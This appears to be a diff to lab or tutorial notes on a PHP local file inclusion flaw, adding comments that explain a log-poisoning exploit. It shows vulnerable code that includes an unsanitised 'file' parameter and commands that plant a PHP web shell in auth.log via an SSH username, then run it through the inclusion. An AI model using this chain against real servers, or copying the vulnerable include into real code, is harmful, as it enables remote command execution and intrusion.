@@ -4,6 +4,7 @@
    $file = $_GET['file'];
    if(isset($file))
    {
+       // renders a file provdided with php code.
        include("$file");
    }
    else
@@ -13,6 +14,6 @@
    ?>
 ```
 ```bash
-ssh '<?php system($_GET['c']); ?>'@$VIP
-http://$VIP/lfi/lfi.php?file=/var/log/auth.log&c=ifconfig
+ssh '<?php system($_GET['c']); ?>'@$VIP  # This makes an entry in auth.log  
+http://$VIP/lfi/lfi.php?file=/var/log/auth.log&c=ifconfig  # When the auth.log is rendered the variable c is evaluated
 ```
